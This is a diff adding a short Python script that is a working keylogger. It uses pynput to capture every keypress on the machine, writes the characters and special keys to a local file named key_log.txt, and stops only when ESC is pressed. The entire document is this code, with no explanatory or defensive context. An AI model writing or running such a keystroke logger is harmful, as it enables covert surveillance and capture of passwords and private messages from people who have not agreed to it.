@@ -1,0 +1,31 @@
+from pynput import keyboard
+
+# Log file path
+log_file = "key_log.txt"
+
+# Function to write keys to a file
+def write_to_file(key):
+    with open(log_file, "a") as f:
+        try:
+            f.write(f"{key.char}")
+        except AttributeError:
+            if key == keyboard.Key.space:
+                f.write(" ")
+            elif key == keyboard.Key.enter:
+                f.write("\n")
+            else:
+                f.write(f" [{key}] ")
+
+# Event: when a key is pressed
+def on_press(key):
+    write_to_file(key)
+
+# Event: when a key is released
+def on_release(key):
+    # Stop the listener on ESC key
+    if key == keyboard.Key.esc:
+        return False
+
+# Start the listener
+with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+    listener.join()
